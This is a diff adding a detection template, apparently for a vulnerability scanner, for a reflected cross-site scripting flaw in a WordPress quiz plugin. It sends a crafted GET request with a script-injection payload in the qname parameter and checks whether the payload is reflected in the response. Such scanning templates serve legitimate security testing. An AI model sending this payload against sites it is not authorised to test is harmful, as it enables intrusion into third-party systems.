@@ -1,0 +1,31 @@
+id: wp-qwiz-online-xss
+info:
+  name: Qwiz Online Quizzes And Flashcards <= 3.36 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wordpress
+  - wp-plugin
+  - wp
+  - wpscan
+  - packetstorm
+  - qwiz-online-quizzes-and-flashcards
+  - xss
+  - vuln
+requests:
+- raw:
+  - 'GET /wp-content/plugins/qwiz-online-quizzes-and-flashcards/registration_complete.php?&qname=%3C/script%3E%3Cscript%3Ealert(document.domain)%3C/script%3E
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains_all(body, "quizzes/flashcard", "</script><script>alert(document.domain)</script>")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
